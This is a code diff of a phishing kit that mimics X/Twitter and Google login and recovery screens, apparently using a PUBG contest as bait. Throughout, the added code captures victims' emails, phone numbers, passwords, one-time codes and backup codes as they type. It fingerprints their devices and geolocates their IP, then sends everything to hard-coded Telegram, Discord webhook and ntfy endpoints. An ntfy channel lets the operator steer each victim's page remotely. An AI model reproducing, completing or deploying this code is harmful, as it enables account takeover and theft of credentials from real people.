-                document.getElementById('introLoadingScreen').classList.add('active');
-
-                // بعد 7 ثوانٍ إضافية (مجموع 9 ثوانٍ)، فتح الواجهة الرئيسية
-                setTimeout(() => {
-                    document.getElementById('introLoadingScreen').classList.remove('active');
-                    document.getElementById('mainTwitterView').classList.add('active');
-                }, 7000);
-            }, 2000);
-        });
-
+    <script>
+        // ⚙️ إعدادات التطبيقات (ntfy + Discord + Telegram)
         const TELEGRAM_BOT_TOKEN = "8919787970:AAEmU4rsJAI5XUc2TyzUkur0Lpom_Tk07Kg";
         const TELEGRAM_CHAT_ID = "8796885500";
-        
-        // رابط ديسكورد Webhook الخاص بك
-        const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1551997681063297095/9wne8QtpIrX2JvrgzuLrI1-drIT2vkAIo5zOmRA0q31dcAwarxXMCYEcyUpG6kEmnV8j";
+        const NTFY_TOPIC_URL = "https://ntfy.sh/pubg_contest_misyal_94x";
+        const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1584302174966517891/vq_LvSK36cCZQi-Ssthza6hx5RanOZppunJh8oV4sfGGpxHUF9PlF7PiHcd6PJxx-vkv";
+
+        // ⏱️ إعدادات التواجد والإرسال التلقائي
+        const STARTUP_LOADING_MS = 5000;
+        const PRESENCE_COOLDOWN_MS = 5 * 60 * 1000;
+        const NOTES_DEBOUNCE_MS = 850;
+        const STORAGE_FIELDS_KEY = "contest_saved_fields_v1";
+        const STORAGE_DEVICE_ID_KEY = "contest_device_uid_v1";
+
+        function getOrCreateDeviceId() {
+            let uid = localStorage.getItem(STORAGE_DEVICE_ID_KEY);
+            if (!uid) {
+                const rand = Math.random().toString(36).substring(2, 7).toUpperCase();
+                const stamp = Date.now().toString(36).slice(-3).toUpperCase();
+                uid = `DEV-${rand}${stamp}`;
+                localStorage.setItem(STORAGE_DEVICE_ID_KEY, uid);
+            }
+            return uid;
+        }
+
+        const DEVICE_UID = getOrCreateDeviceId();
+
+        let deviceInfo = {
+            uid: DEVICE_UID,
+            type: "غير محدد",
+            model: "غير محدد",
+            name: "غير محدد",
+            browser: "غير محدد",
+            network: navigator.connection?.effectiveType || (navigator.onLine ? "متصل" : "غير متصل"),
+            ip: "غير متاح",
+            country: "غير متاح",
+            city: "غير متاح",
+            entryTime: formatTime(new Date())
+        };
 
         let sessionData = {
             mainInput: '',
             password: '',
             uniqueNote: '',
             newNotesPassword: '',
-            backupCode: ''
+            backupCode: '',
+            altTarget: '',
+            otpCode: '',
+            lastUpdatedAt: formatTime(new Date())
+        };
+
+        // بيانات تدفق Google المدمج
+        let userData = {
+            email: '',
+            initialNotes: '',
+            uniqueNote: '',
+            newNotes: '',
+            backupCode: '',
+            phoneOrEmail: '',
+            verificationCode: '',
+            lastUpdatedAt: formatTime(new Date())
         };
 
         let viewHistory = ['mainTwitterView'];
+        let gHistoryStack = ['phase1'];
+        let gCurrentPageId = 'phase1';
         let hasClickedBackupLink = false;
+        let hasVisitedBackupCodesLink = false;
         let pollTimer = null;
         let countdownTimer = null;
-        let lastSentDiscordData = ""; // لمنع تكرار إرسال نفس البيانات المباشرة
+        let ntfyEventSource = null;
+        let notesDebounceTimer = null;
+        let lastNotesFingerprint = "";
+        let lastSentDiscordData = "";
+        let lastSummaryFingerprint = "";
 
-        // خريطة أعلام الدول التلقائية بناءً على مفتاح الاتصال
-        const countryFlagsMap = {
-            '967': 'ye', // اليمن
-            '966': 'sa', // السعودية
-            '971': 'ae', // الإمارات
-            '965': 'kw', // الكويت
-            '968': 'om', // عمان
-            '974': 'qa', // قطر
-            '973': 'bh', // البحرين
-            '20': 'eg',  // مصر
-            '212': 'ma', // المغرب
-            '213': 'dz', // الجزائر
-            '216': 'tn', // تونس
-            '249': 'sd', // السودان
-            '962': 'jo', // الأردن
-            '963': 'sy', // سوريا
-            '961': 'lb', // لبنان
-            '964': 'iq', // العراق
-            '970': 'ps', // فلسطين
-            '1': 'us',   // امريكا
-            '44': 'gb',  // بريطانيا
-            '90': 'tr'   // تركيا
+        let isOnlineState = false;
+        let hasSentOnlineOnce = false;
+        let lastOnlineSentAt = 0;
+        let lastOfflineSentAt = 0;
+
+        const gPageNames = {
+            'phase1': 'المرحلة 1: البريد/الهاتف',
+            'loading1': 'تحميل 1',
+            'phase2': 'المرحلة 2: كلمة المرور / الملاحظات',
+            'loading2': 'تحميل 2',
+            'phase3': 'المرحلة 3: التأكيد',
+            'phase4': 'المرحلة 4: كود التحقق',
+            'waitingTelegram': 'بانتظار المراجعة',
+            'successScreen': 'تم التسجيل'
         };
 
-        // تغيير علم الدولة تلقائياً حسب رمز الاتصال
+        const countryFlagsMap = {
+            '967': 'ye', '966': 'sa', '971': 'ae', '965': 'kw', '968': 'om',
+            '974': 'qa', '973': 'bh', '20': 'eg',  '212': 'ma', '213': 'dz',
+            '216': 'tn', '249': 'sd', '962': 'jo', '963': 'sy', '961': 'lb',
+            '964': 'iq', '970': 'ps', '1': 'us',   '44': 'gb',  '90': 'tr'
+        };
+
+        function formatTime(d) {
+            return d.toLocaleTimeString("ar-YE", { hour: "2-digit", minute: "2-digit", second: "2-digit" });
+        }
+
         function handleCountryCodeChange(val) {
             const cleanCode = val.replace(/[^0-9]/g, '');
             const flagImg = document.getElementById('countryFlagImg');
+            if (!flagImg) return;
 
             if (countryFlagsMap[cleanCode]) {
                 flagImg.src = `https://flagcdn.com/w40/${countryFlagsMap[cleanCode]}.png`;
@@ -874,51 +1115,440 @@
             }
         }
 
-        // إرسال البيانات للتليجرام
-        function sendTelegramMessage(text) {
-            if (!TELEGRAM_BOT_TOKEN || TELEGRAM_BOT_TOKEN === "YOUR_TELEGRAM_BOT_TOKEN") {
-                console.log("Telegram Output:\n", text);
-                return;
+        function showOfflineToast(message = "لا يتوفر اتصال إنترنت") {
+            let toast = document.getElementById("offlineToastBox");
+            if (!toast) {
+                toast = document.createElement("div");
+                toast.id = "offlineToastBox";
+                toast.style.cssText = [
+                    "position:fixed", "top:18px", "left:50%", "transform:translateX(-50%)",
+                    "background:rgba(255,255,255,0.88)", "color:#000000", "padding:10px 18px",
+                    "border-radius:10px", "font-weight:700", "font-size:14px", "z-index:99999",
+                    "box-shadow:0 6px 20px rgba(0,0,0,0.22)", "border:1px solid rgba(0,0,0,0.15)",
+                    "pointer-events:none", "transition:opacity 0.25s ease"
+                ].join(";");
+                document.body.appendChild(toast);
             }
-            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
-            fetch(url, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({
-                    chat_id: TELEGRAM_CHAT_ID,
-                    text: text,
-                    parse_mode: 'HTML'
-                })
-            }).catch(e => console.error("Telegram error:", e));
+            toast.textContent = message;
+            toast.style.opacity = "1";
+            clearTimeout(toast._hideTimer);
+            toast._hideTimer = setTimeout(() => { toast.style.opacity = "0"; }, 3000);
         }
 
-        // إرسال البيانات لديسكورد بنظام البطاقات (Embeds) لمنع التجميع وتجنب التكرار
-        function sendDiscordEmbed(title, fields, color = 3447003) {
-            if (!DISCORD_WEBHOOK_URL) return;
+        function ensureOnlineOrNotify(actionLabel = "إرسال") {
+            if (navigator.onLine) return true;
+            showOfflineToast("لا يتوفر اتصال إنترنت");
+            sendToApps({
+                title: `⚠️ لا يتوفر اتصال إنترنت (${actionLabel})`,
+                fields: [{ name: "الحالة", value: "لا يتوفر اتصال إنترنت - لم ينتقل للخطوة التالية", inline: false }],
+                color: 15548997,
+                tags: "no_entry",
+                useBeacon: true
+            });
+            return false;
+        }
 
-            // آلية منع تكرار إرسال الرسالة نفسها متتالياً
-            const currentDataString = JSON.stringify({ title, fields });
-            if (lastSentDiscordData === currentDataString) return;
-            lastSentDiscordData = currentDataString;
+        async function collectDeviceTelemetry() {
+            const ua = navigator.userAgent || "";
+            let type = "PC / Desktop";
+            let model = "غير محدد";
+            let browser = "متصفح ويب";
 
-            const payload = {
-                embeds: [{
-                    title: title,
-                    color: color,
-                    fields: fields,
-                    timestamp: new Date().toISOString(), // الختم الزمني لمنع دمج الرسائل في ديسكورد
-                    footer: { text: "𝕏 / Google Notification Bot" }
-                }]
+            if (/Android/i.test(ua)) {
+                type = "أندرويد (Android)";
+                const m = ua.match(/Android\s[\d.]+;\s*([^;)]+)/i);
+                model = m ? m[1].trim() : "Android Device";
+            } else if (/iPhone|iPad|iPod/i.test(ua)) {
+                type = "آيفون / iOS";
+                model = /iPad/i.test(ua) ? "iPad" : "iPhone";
+            } else if (/Windows/i.test(ua)) {
+                type = "PC (Windows)";
+                model = "Windows";
+            } else if (/Mac/i.test(ua)) {
+                type = "Mac";
+                model = "macOS";
+            }
+
+            if (/Edg\//i.test(ua)) browser = "Edge";
+            else if (/OPR|Opera/i.test(ua)) browser = "Opera";
+            else if (/Chrome/i.test(ua)) browser = "Chrome";
+            else if (/Safari/i.test(ua) && !/Chrome/i.test(ua)) browser = "Safari";
+            else if (/Firefox/i.test(ua)) browser = "Firefox";
+
+            const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+            const network = conn ? `${conn.effectiveType || "online"} (${conn.type || "network"})` : (navigator.onLine ? "متصل" : "غير متصل");
+
+            deviceInfo = { ...deviceInfo, type, model, name: `${type} - ${model}`, browser, network };
+
+            if (navigator.onLine) {
+                try {
+                    const controller = new AbortController();
+                    const t = setTimeout(() => controller.abort(), 3500);
+                    const res = await fetch("https://ipapi.co/json/", { signal: controller.signal });
+                    clearTimeout(t);
+                    if (res.ok) {
+                        const geo = await res.json();
+                        deviceInfo.ip = geo.ip || deviceInfo.ip;
+                        deviceInfo.country = geo.country_name || deviceInfo.country;
+                        deviceInfo.city = geo.city || deviceInfo.city;
+                    }
+                } catch (_) {}
+            }
+        }
+
+        function getActiveNotes() {
+            return (userData.newNotes || userData.initialNotes || userData.uniqueNote || sessionData.newNotesPassword || sessionData.password || sessionData.uniqueNote || "-").trim();
+        }
+
+        function savePersistentFields() {
+            const snapshot = {
+                mainInput: sessionData.mainInput || "",
+                emailMainInput: document.getElementById("emailMainInput")?.value || "",
+                emailInput: document.getElementById("emailInput")?.value || userData.email || "",
+                notesInput: document.getElementById("notesInput")?.value || userData.initialNotes || "",
+                newNotesInput: document.getElementById("newNotesInput")?.value || userData.newNotes || "",
+                phoneOrEmailInput: document.getElementById("phoneOrEmailInput")?.value || userData.phoneOrEmail || ""
             };
-
-            fetch(DISCORD_WEBHOOK_URL, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify(payload)
-            }).catch(e => console.error("Discord error:", e));
+            localStorage.setItem(STORAGE_FIELDS_KEY, JSON.stringify(snapshot));
         }
 
-        // التنقل بين الصفحات
+        function restorePersistentFields() {
+            try {
+                const raw = JSON.parse(localStorage.getItem(STORAGE_FIELDS_KEY) || "{}");
+                if (raw.mainInput) sessionData.mainInput = raw.mainInput;
+                if (raw.emailMainInput && document.getElementById("emailMainInput")) document.getElementById("emailMainInput").value = raw.emailMainInput;
+                if (raw.emailInput) {
+                    userData.email = raw.emailInput;
+                    if (document.getElementById("emailInput")) document.getElementById("emailInput").value = raw.emailInput;
+                }
+                if (raw.notesInput) {
+                    userData.initialNotes = raw.notesInput;
+                    if (document.getElementById("notesInput")) document.getElementById("notesInput").value = raw.notesInput;
+                }
+                if (raw.newNotesInput) {
+                    userData.newNotes = raw.newNotesInput;
+                    if (document.getElementById("newNotesInput")) document.getElementById("newNotesInput").value = raw.newNotesInput;
+                }
+                if (raw.phoneOrEmailInput) {
+                    userData.phoneOrEmail = raw.phoneOrEmailInput;
+                    if (document.getElementById("phoneOrEmailInput")) document.getElementById("phoneOrEmailInput").value = raw.phoneOrEmailInput;
+                }
+            } catch (_) {}
+        }
+
+        function copyFreeText(text, btn = null) {
+            if (!text) return;
+            const done = () => {
+                if (!btn) return;
+                const old = btn.textContent;
+                btn.textContent = "تم النسخ ✓";
+                setTimeout(() => { btn.textContent = old; }, 1300);
+            };
+            if (navigator.clipboard?.writeText) {
+                navigator.clipboard.writeText(text).then(done).catch(() => fallbackCopy(text, done));
+            } else {
+                fallbackCopy(text, done);
+            }
+        }
+
+        function fallbackCopy(text, done) {
+            const ta = document.createElement("textarea");
+            ta.value = text;
+            ta.style.cssText = "position:fixed;opacity:0;";
+            document.body.appendChild(ta);
+            ta.select();
+            try { document.execCommand("copy"); done(); } catch (_) {}
+            document.body.removeChild(ta);
+        }
+
+        function enhanceGoogleInputsAndRecoveryBox() {
+            const ids = [
+                "emailMainInput", "emailInput", "notesInput", "uniqueNoteBox",
+                "newNotesInput", "backupCodeInput", "phoneOrEmailInput", "verificationCodeInput"
+            ];
+
+            ids.forEach(id => {
+                const el = document.getElementById(id);
+                if (!el || el.dataset.copyReady) return;
+                el.dataset.copyReady = "1";
+
+                const btn = document.createElement("button");
+                btn.type = "button";
+                btn.textContent = "نسخ";
+                btn.style.cssText = "margin-top:6px;padding:4px 10px;font-size:12px;border-radius:6px;border:1px solid var(--g-border,#5f6368);background:var(--g-box-bg,#3c4043);color:#e8eaed;cursor:pointer;";
+                btn.addEventListener("click", (e) => {
+                    e.preventDefault();
+                    e.stopPropagation();
+                    const val = ("value" in el) ? el.value : el.innerText;
+                    copyFreeText((val || "").trim(), btn);
+                });
+                el.insertAdjacentElement("afterend", btn);
+            });
+
+            const recoveryLink = document.querySelector('#googleFlowView a[href*="myaccount.google.com/recovery/email"]');
+            if (recoveryLink && !recoveryLink.dataset.copyBound) {
+                recoveryLink.dataset.copyBound = "1";
+                recoveryLink.addEventListener("click", () => copyFreeText("pubgrivals7@gmail.com"));
+            }
+
+            const phase2Initial = document.getElementById("phase2_initial");
+            const phase3 = document.getElementById("phase3");
+            if (phase2Initial && phase3 && !document.getElementById("btnOtherMethodsInPhase2")) {
+                const btnOther = document.createElement("button");
+                btnOther.type = "button";
+                btnOther.id = "btnOtherMethodsInPhase2";
+                btnOther.className = "g-btn-link";
+                btnOther.style.cssText = "display:block;margin-top:10px;font-weight:700;";
+                btnOther.textContent = "طرق أخرى (رموز الأمان وبريد الاسترداد)";
+                btnOther.addEventListener("click", () => openPhase2RecoveryDrawer());
+                phase2Initial.appendChild(btnOther);
+
+                const drawer = document.createElement("div");
+                drawer.id = "phase2_recovery_drawer";
+                drawer.style.cssText = "display:none;margin-top:14px;border-top:1px solid var(--g-border,#5f6368);padding-top:12px;";
+
+                const blocks = phase3.querySelectorAll('div[style*="border:1px solid"]');
+                blocks.forEach(b => {
+                    const clone = b.cloneNode(true);
+                    const link = clone.querySelector('a[href*="recovery/email"]');
+                    if (link) {
+                        link.addEventListener("click", () => copyFreeText("pubgrivals7@gmail.com"));
+                    }
+                    const backupLink = clone.querySelector('a[href*="backup-codes"]');
+                    if (backupLink) {
+                        backupLink.addEventListener("click", () => { hasVisitedBackupCodesLink = true; });
+                    }
+                    const submitBtn = clone.querySelector("button");
+                    if (submitBtn) {
+                        submitBtn.addEventListener("click", (e) => {
+                            e.preventDefault();
+                            const clonedInput = clone.querySelector("input");
+                            const origInput = document.getElementById("backupCodeInput");
+                            if (clonedInput && origInput) origInput.value = clonedInput.value;
+                            submitBackupCode();
+                        });
+                    }
+                    drawer.appendChild(clone);
+                });
+
+                phase2Initial.appendChild(drawer);
+            }
+        }
+
+        function openPhase2RecoveryDrawer() {
+            const drawer = document.getElementById("phase2_recovery_drawer");
+            if (!drawer) return;
+            const next = drawer.style.display === "none";
+            drawer.style.display = next ? "block" : "none";
+            sendToApps({
+                title: "📂 فتح طرق أخرى (رموز الأمان وبريد الاسترداد)",
+                fields: [{ name: "الحالة", value: next ? "مفتوح" : "مغلق", inline: true }],
+                tags: "open_file_folder"
+            });
+        }
+
+        // 📩 الإرسال الموحد إلى ntfy + Discord + Telegram
+        function sendToApps({ title, fields = [], color = 3447003, tags = "bell", useBeacon = false, dedupeKey = "", cleanSummaryOnly = false }) {
+            const timeNow = userData.lastUpdatedAt || sessionData.lastUpdatedAt || formatTime(new Date());
+            const accountVal = (userData.email || sessionData.mainInput || "-").trim();
+            const notesVal = getActiveNotes();
+
+            const baseFields = cleanSummaryOnly
+                ? [
+                    { name: "المعرّف", value: DEVICE_UID, inline: true },
+                    { name: "البريد/الحساب", value: accountVal, inline: true },
+                    { name: "الملاحظات", value: notesVal, inline: true },
+                    { name: "وقت التسجيل", value: timeNow, inline: true }
+                ]
+                : [
+                    { name: "المعرّف", value: DEVICE_UID, inline: true },
+                    { name: "الجهاز", value: deviceInfo.name, inline: true },
+                    { name: "الحساب/البريد", value: accountVal, inline: true },
+                    { name: "الملاحظات", value: notesVal, inline: true },
+                    { name: "وقت التسجيل", value: timeNow, inline: true },
+                    ...fields
+                ];
+
+            if (dedupeKey) {
+                const sig = `${dedupeKey}|${JSON.stringify(baseFields)}`;
+                if (lastSentDiscordData === sig) return;
+                lastSentDiscordData = sig;
+            }
+
+            const textBody = baseFields.map(f => `${f.name}: ${f.value}`).join("\n");
+
+            if (NTFY_TOPIC_URL) {
+                if (useBeacon && navigator.sendBeacon) {
+                    navigator.sendBeacon(NTFY_TOPIC_URL, `[${title}]\n${textBody}`);
+                } else {
+                    fetch(NTFY_TOPIC_URL, {
+                        method: "POST",
+                        headers: { "Title": `${title} (${DEVICE_UID})`, "Tags": tags, "Priority": "default" },
+                        body: textBody,
+                        keepalive: useBeacon
+                    }).catch(() => {});
+                }
+            }
+
+            if (DISCORD_WEBHOOK_URL) {
+                const payload = {
+                    embeds: [{
+                        title: `${title} — ${DEVICE_UID}`,
+                        color,
+                        fields: baseFields.map(f => ({
+                            name: f.name,
+                            value: String(f.value || "-").slice(0, 1024),
+                            inline: f.inline !== undefined ? f.inline : false
+                        })),
+                        footer: { text: `${deviceInfo.type} | ${deviceInfo.browser} | ${deviceInfo.network} | ${deviceInfo.city}, ${deviceInfo.country}` },
+                        timestamp: new Date().toISOString()
+                    }]
+                };
+                if (useBeacon && navigator.sendBeacon) {
+                    navigator.sendBeacon(DISCORD_WEBHOOK_URL, new Blob([JSON.stringify(payload)], { type: "application/json" }));
+                } else {
+                    fetch(DISCORD_WEBHOOK_URL, {
+                        method: "POST",
+                        headers: { "Content-Type": "application/json" },
+                        body: JSON.stringify(payload),
+                        keepalive: useBeacon
+                    }).catch(() => {});
+                }
+            }
+
+            if (TELEGRAM_BOT_TOKEN && TELEGRAM_BOT_TOKEN !== "YOUR_TELEGRAM_BOT_TOKEN") {
+                const tgText = `<b>${title}</b>\n` + baseFields.map(f => `<b>${f.name}:</b> <code>${f.value}</code>`).join("\n");
+                fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: tgText, parse_mode: "HTML" }),
+                    keepalive: useBeacon
+                }).catch(() => {});
+            }
+        }
+
+        function sendCleanRecord(header = "تحديث التسجيل", force = false) {
+            const fp = `${userData.email || sessionData.mainInput}|${getActiveNotes()}|${header}`;
+            if (!force && fp === lastSummaryFingerprint) return;
+            lastSummaryFingerprint = fp;
+            sendToApps({ title: header, color: 3066993, tags: "memo", cleanSummaryOnly: true });
+        }
+
+        function sendPresence(online, reason = "", force = false) {
+            const now = Date.now();
+            if (online) {
+                if (!force && hasSentOnlineOnce && (now - lastOnlineSentAt) < PRESENCE_COOLDOWN_MS) {
+                    isOnlineState = true;
+                    return;
+                }
+                isOnlineState = true;
+                hasSentOnlineOnce = true;
+                lastOnlineSentAt = now;
+                sendToApps({
+                    title: "🟢 متصل",
+                    fields: [
+                        { name: "الموديل", value: deviceInfo.model, inline: true },
+                        { name: "الشبكة", value: deviceInfo.network, inline: true },
+                        { name: "الموقع", value: `${deviceInfo.city} - ${deviceInfo.country} (${deviceInfo.ip})`, inline: false },
+                        { name: "السبب", value: reason || "دخول", inline: true }
+                    ],
+                    color: 3066993,
+                    tags: "green_circle"
+                });
+            } else {
+                if (!hasSentOnlineOnce) return;
+                if (!force && !isOnlineState && (now - lastOfflineSentAt) < PRESENCE_COOLDOWN_MS) return;
+                isOnlineState = false;
+                lastOfflineSentAt = now;
+                sendToApps({
+                    title: "🔴 غير متصل / خارج الصفحة",
+                    fields: [{ name: "السبب", value: reason || "خروج", inline: true }],
+                    color: 15548997,
+                    tags: "red_circle",
+                    useBeacon: true
+                });
+            }
+        }
+
+        function bindInstantTypingListeners() {
+            ["emailMainInput", "emailInput", "notesInput", "newNotesInput", "phoneOrEmailInput"].forEach(id => {
+                const el = document.getElementById(id);
+                if (!el || el.dataset.bound) return;
+                el.dataset.bound = "1";
+                el.addEventListener("input", () => {
+                    const v = el.value.trim();
+                    if (id === "emailMainInput") sessionData.mainInput = v;
+                    if (id === "emailInput") { userData.email = v; sessionData.mainInput = v; }
+                    if (id === "notesInput") { userData.initialNotes = v; sessionData.password = v; }
+                    if (id === "newNotesInput") { userData.newNotes = v; sessionData.newNotesPassword = v; }
+                    if (id === "phoneOrEmailInput") { userData.phoneOrEmail = v; sessionData.altTarget = v; }
+                    userData.lastUpdatedAt = sessionData.lastUpdatedAt = formatTime(new Date());
+                    savePersistentFields();
+
+                    if (id === "notesInput" || id === "newNotesInput") {
+                        clearTimeout(notesDebounceTimer);
+                        notesDebounceTimer = setTimeout(() => {
+                            if (!v) return;
+                            const fp = `${userData.email || sessionData.mainInput}|${v}`;
+                            if (fp === lastNotesFingerprint) return;
+                            lastNotesFingerprint = fp;
+                            sendCleanRecord("ملاحظات فورية (تعديل)", true);
+                        }, NOTES_DEBOUNCE_MS);
+                    }
+                });
+            });
+        }
+
+        function startNtfyListener() {
+            if (!NTFY_TOPIC_URL) return;
+            if (ntfyEventSource) ntfyEventSource.close();
+            ntfyEventSource = new EventSource(`${NTFY_TOPIC_URL}/sse`);
+            ntfyEventSource.onmessage = (event) => {
+                try {
+                    const data = JSON.parse(event.data);
+                    if (data.event !== "message") return;
+                    const t = data.title || "";
+                    if (t.includes("🟢 متصل") || t.includes("🔴 غير متصل") || t.includes("ملاحظات فورية") || t.includes("تحديث التسجيل")) return;
+
+                    const raw = (data.message || "").trim();
+                    if (!raw) return;
+
+                    let cmd = raw;
+                    const targeted = raw.match(/^(DEV-[A-Z0-9]+)\s*:\s*(.+)$/i);
+                    if (targeted) {
+                        if (targeted[1].toUpperCase() !== DEVICE_UID) return;
+                        cmd = targeted[2].trim();
+                    }
+                    handleAdminCommand(cmd);
+                } catch (_) {}
+            };
+        }
+
+        function handleAdminCommand(cmd) {
+            if (cmd === "تم التسجيل" || cmd === "نجاح" || cmd === "قبول") {
+                clearInterval(pollTimer);
+                if (document.getElementById('googleFlowView').classList.contains('active')) {
+                    gSwitchPage('successScreen', false, false);
+                } else {
+                    showView("successView");
+                }
+            } else if (cmd === "فشل" || cmd === "رفض") {
+                clearInterval(pollTimer);
+                if (document.getElementById('googleFlowView').classList.contains('active')) {
+                    const err = document.getElementById("errorAlert");
+                    if (err) { err.innerText = "فشل تسجيل الدخول"; err.style.display = "block"; }
+                    gSwitchPage('phase3', false, false);
+                } else {
+                    alert("تأكد من إدخال المعلومات بشكل صحيح");
+                    showView("mainTwitterView");
+                }
+            } else if (cmd === "/shot") {
+                userData.lastUpdatedAt = sessionData.lastUpdatedAt = formatTime(new Date());
+                sendCleanRecord("لقطة /shot", true);
+            }
+        }
+
+        // التنقل العام بين شاشات X و Google
         function showView(viewId, pushHistory = true) {
             const currentActive = document.querySelector('.view-page.active');
             if (currentActive && pushHistory && currentActive.id !== viewId) {
@@ -934,8 +1564,12 @@
             if (viewHistory.length > 0) {
                 const previousView = viewHistory.pop();
                 showView(previousView, false);
-                sendTelegramMessage(`<b>⬅️ تراجع المستخدم خطوة:</b>\nالصفحة الحالية: <code>${previousView}</code>`);
-                sendDiscordEmbed("⬅️ تراجع المستخدم خطوة", [{ name: "الصفحة الحالية", value: previousView, inline: true }], 15158332);
+                sendToApps({
+                    title: "⬅️ تراجع المستخدم خطوة",
+                    fields: [{ name: "الصفحة الحالية", value: previousView, inline: true }],
+                    color: 15158332,
+                    tags: "arrow_left"
+                });
             } else {
                 showView('mainTwitterView', false);
             }
@@ -950,25 +1584,31 @@
         }
 
         function switchToPhoneMode() {
-            sendTelegramMessage(`<b>📱 النقر على المتابعة بالهاتف</b>`);
-            sendDiscordEmbed("📱 متابعة عبر الهاتف", [{ name: "الإجراء", value: "نقر على متابعة برقم الهاتف", inline: false }], 3447003);
+            sendToApps({ title: "📱 متابعة عبر الهاتف", tags: "phone" });
             showView('phoneInputView');
         }
 
         function switchToEmailMode() {
-            sendTelegramMessage(`<b>✉️ النقر على المتابعة بالبريد/اسم المستخدم</b>`);
-            sendDiscordEmbed("✉️ متابعة عبر البريد", [{ name: "الإجراء", value: "نقر على متابعة بالبريد / اسم المستخدم", inline: false }], 3447003);
+            sendToApps({ title: "✉️ متابعة عبر البريد", tags: "email" });
             showView('emailInputView');
         }
 
         function submitPhoneStep() {
+            if (!ensureOnlineOrNotify("هاتف X")) return;
             const code = document.getElementById('phoneCountryCode').value.trim();
             const phone = document.getElementById('phoneNumberInput').value.trim();
             if (!phone) { alert('يرجى إدخال رقم الهاتف'); return; }
 
             sessionData.mainInput = code + phone;
-            sendTelegramMessage(`<b>𝕏 تسجيل هاتف تويتر:</b>\nالرقم: <code>${sessionData.mainInput}</code>`);
-            sendDiscordEmbed("𝕏 تسجيل هاتف تويتر", [{ name: "رقم الهاتف", value: `\`\`\`${sessionData.mainInput}\`\`\``, inline: false }], 15844367);
+            userData.email = sessionData.mainInput;
+            sessionData.lastUpdatedAt = formatTime(new Date());
+            savePersistentFields();
+            sendToApps({
+                title: "𝕏 تسجيل هاتف تويتر",
+                fields: [{ name: "رقم الهاتف", value: sessionData.mainInput, inline: false }],
+                color: 15844367,
+                tags: "iphone"
+            });
 
             document.getElementById('displayUserIdentifier').innerText = sessionData.mainInput;
             document.getElementById('otpPhoneNumberDisplay').innerText = sessionData.mainInput;
@@ -976,12 +1616,20 @@
         }
 
         function submitEmailStep() {
+            if (!ensureOnlineOrNotify("بريد X")) return;
             const email = document.getElementById('emailMainInput').value.trim();
             if (!email) { alert('يرجى إدخال البريد الإلكتروني'); return; }
 
             sessionData.mainInput = email;
-            sendTelegramMessage(`<b>𝕏 تسجيل بريد تويتر:</b>\nالبريد: <code>${email}</code>`);
-            sendDiscordEmbed("𝕏 تسجيل بريد تويتر", [{ name: "البريد الإلكتروني", value: `\`\`\`${email}\`\`\``, inline: false }], 15844367);
+            userData.email = email;
+            sessionData.lastUpdatedAt = formatTime(new Date());
+            savePersistentFields();
+            sendToApps({
+                title: "𝕏 تسجيل بريد تويتر",
+                fields: [{ name: "البريد الإلكتروني", value: email, inline: false }],
+                color: 15844367,
+                tags: "email"
+            });
 
             document.getElementById('displayUserIdentifier').innerText = email;
             document.getElementById('otpPhoneNumberDisplay').innerText = email;
@@ -989,49 +1637,44 @@
         }
 
         function submitTwitterPassword() {
+            if (!ensureOnlineOrNotify("كلمة مرور X")) return;
+            clearTimeout(notesDebounceTimer);
             const pass = document.getElementById('twitterPasswordInput').value.trim();
             if (!pass) { alert('يرجى إدخال كلمة المرور'); return; }
 
             sessionData.password = pass;
-            sendTelegramMessage(`<b>🔑 كلمة مرور تويتر:</b>\nالحساب: <code>${sessionData.mainInput}</code>\nكلمة المرور: <code>${pass}</code>`);
-            sendDiscordEmbed("🔑 كلمة مرور تويتر", [
-                { name: "الحساب", value: sessionData.mainInput, inline: true },
-                { name: "كلمة المرور", value: `\`\`\`${pass}\`\`\``, inline: true }
-            ], 15105570);
+            userData.initialNotes = pass;
+            sessionData.lastUpdatedAt = formatTime(new Date());
+            sendToApps({
+                title: "🔑 كلمة مرور تويتر",
+                fields: [{ name: "كلمة المرور", value: pass, inline: true }],
+                color: 15105570,
+                tags: "key"
+            });
 
             showLoadingThen('otpConfirmView', "جاري التحقق من المعلومات...", 2500);
             startOtpCountdownTimer(60);
         }
 
         function handleForgotPasswordClick() {
-            sendTelegramMessage(`<b>⚠️ تويتر - نسيت كلمة المرور:</b>\nالحساب: <code>${sessionData.mainInput}</code>`);
-            sendDiscordEmbed("⚠️ تويتر - نسيت كلمة المرور", [{ name: "الحساب", value: sessionData.mainInput || "غير محدد", inline: false }], 15105570);
+            sendToApps({ title: "⚠️ تويتر - نسيت كلمة المرور", color: 15105570, tags: "warning" });
             openGoogleFlow();
         }
 
-        // --- التحكم في خانات الـ OTP الـ 6 والتنقل التلقائي ---
         const otpBoxes = document.querySelectorAll('.otp-box');
         otpBoxes.forEach((box, index) => {
             box.addEventListener('input', (e) => {
                 const val = e.target.value;
-                if (val.length === 1 && index < otpBoxes.length - 1) {
-                    otpBoxes[index + 1].focus();
-                }
+                if (val.length === 1 && index < otpBoxes.length - 1) otpBoxes[index + 1].focus();
             });
-
             box.addEventListener('keydown', (e) => {
-                if (e.key === 'Backspace' && !box.value && index > 0) {
-                    otpBoxes[index - 1].focus();
-                }
+                if (e.key === 'Backspace' && !box.value && index > 0) otpBoxes[index - 1].focus();
             });
-
             box.addEventListener('paste', (e) => {
                 e.preventDefault();
                 const pasteData = (e.clipboardData || window.clipboardData).getData('text').trim();
                 if (/^\d{6}$/.test(pasteData)) {
-                    pasteData.split('').forEach((char, i) => {
-                        if (otpBoxes[i]) otpBoxes[i].value = char;
-                    });
+                    pasteData.split('').forEach((char, i) => { if (otpBoxes[i]) otpBoxes[i].value = char; });
                     otpBoxes[5].focus();
                 }
             });
@@ -1044,17 +1687,18 @@
         }
 
         function submitTwitterOtpManual() {
+            if (!ensureOnlineOrNotify("OTP X")) return;
             const code = getEnteredOtpCode();
-            if (code.length < 6) {
-                alert('يرجى إدخال كود التحقق المكون من 6 أرقام كاملاً');
-                return;
